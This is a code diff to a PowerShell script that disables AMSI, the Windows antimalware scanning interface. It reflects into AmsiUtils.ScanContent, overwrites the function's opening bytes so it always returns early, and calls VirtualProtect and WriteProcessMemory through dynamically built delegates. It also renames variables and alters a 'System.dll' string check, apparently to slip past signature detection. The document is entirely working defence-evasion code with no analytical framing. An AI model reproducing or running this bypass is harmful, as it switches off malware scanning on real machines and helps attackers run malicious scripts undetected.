@@ -1,9 +1,9 @@
 function getProcAddress 
 {
     Param ($dllName, $functionName)
-    $getAssemblies = ([AppDomain]::CurrentDomain.GetAssemblies() | Where-Object { $_.GlobalAssemblyCache -And $_.Location.Split('\\')[-1].Equals('System.dll') }).GetType('Microsoft.Win32.UnsafeNativeMethods')
+    $popy = ([AppDomain]::CurrentDomain.GetAssemblies() | Where-Object { $_.GlobalAssemblyCache -And $_.Location.Split('\\')[-1].Contains('stem.dll') }).GetType('Microsoft.Win32.UnsafeNativeMethods')
 
-    return $getAssemblies.GetMethod('GetProcAddress', [Type[]]@([System.Runtime.InteropServices.HandleRef],[String])).Invoke($null, @([System.Runtime.InteropServices.HandleRef](New-Object System.Runtime.InteropServices.HandleRef((New-Object IntPtr), ($getAssemblies.GetMethod('GetModuleHandle')).Invoke($null, @($dllName)))), $functionName))
+    return $popy.GetMethod('GetProcAddress', [Type[]]@([System.Runtime.InteropServices.HandleRef],[String])).Invoke($null, @([System.Runtime.InteropServices.HandleRef](New-Object System.Runtime.InteropServices.HandleRef((New-Object IntPtr), ($popy.GetMethod('GetModuleHandle')).Invoke($null, @($dllName)))), $functionName))
 }
 
 function gDT 
@@ -23,24 +23,32 @@ function gDT
     return $defineDynamicAssembly.CreateType()
 }
 
-[IntPtr]$ptrGO = (getProcAddress amsi.dll AmsiScanBuffer)
+#[IntPtr]$ptrGO = (getProcAddress amsi.dll AmsiScanBuffer)
+
+$flags = [System.Reflection.BindingFlags]::NonPublic -bor [System.Reflection.BindingFlags]::Static
+$type = [Ref].Assembly.GetType("System.Management.Automation.AmsiUtils")
+$method = $type.GetMethod("ScanContent", $flags)
+$ptrGO = $method.MethodHandle.GetFunctionPointer()
+
+
+$ptr = $method.MethodHandle.GetFunctionPointer()
+[IntPtr]$addr = $ptr
+[UIntPtr]$size = [UIntPtr]::new([uint32]6)
+
+[System.Runtime.InteropServices.Marshal]::WriteByte($ptr, 0, 0xB8)
+[System.Runtime.InteropServices.Marshal]::WriteInt32($ptr, 1, 1)
+[System.Runtime.InteropServices.Marshal]::WriteByte($ptr, 5, 0xC3)
 
 [Uint32]$old = 0
 [Uint32]$size = 0x255
 [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((getProcAddress kernel32.dll VirtualProtect), 
     (gDT @([IntPtr], [UIntPtr], [UInt32], [UInt32].MakeByRefType()) ([Bool]))).Invoke([IntPtr]$ptrGO, [UIntPtr]$size, 0x40, [Ref]$old)
 
-[Byte[]] $buf = 0x00
-$gch = [System.Runtime.InteropServices.GCHandle]::Alloc($buf, [System.Runtime.InteropServices.GCHandleType]::Pinned)
-$ptr = $gch.AddrOfPinnedObject()
-
-[long]$toto = [long]$ptrGO+[long]0x80
-
 $handler = -1
 [UIntPtr]$NumBytesWritten = [UIntPtr]::Zero
 $DllPathSize = [UIntPtr][UInt64]( 1)
 [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((getProcAddress kernel32.dll WriteProcessMemory), 
-    (gDT @([IntPtr], [IntPtr], [IntPtr], [UIntPtr], [UIntPtr].MakeByRefType()) ([Bool]))).Invoke([IntPtr]$handler, $toto, $ptr, $DllPathSize, [Ref]$NumBytesWritten)
+    (gDT @([IntPtr], [IntPtr], [IntPtr], [UIntPtr], [UIntPtr].MakeByRefType()) ([Bool]))).Invoke([IntPtr]$handler, $ptrGO, $ptr,  $size, [Ref]$NumBytesWritten)
 
 [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((getProcAddress kernel32.dll VirtualProtect), 
     (gDT @([IntPtr], [UIntPtr], [UInt32], [UInt32].MakeByRefType()) ([Bool]))).Invoke([IntPtr]$ptrGO, [UIntPtr]$size, $old, [Ref]$old)
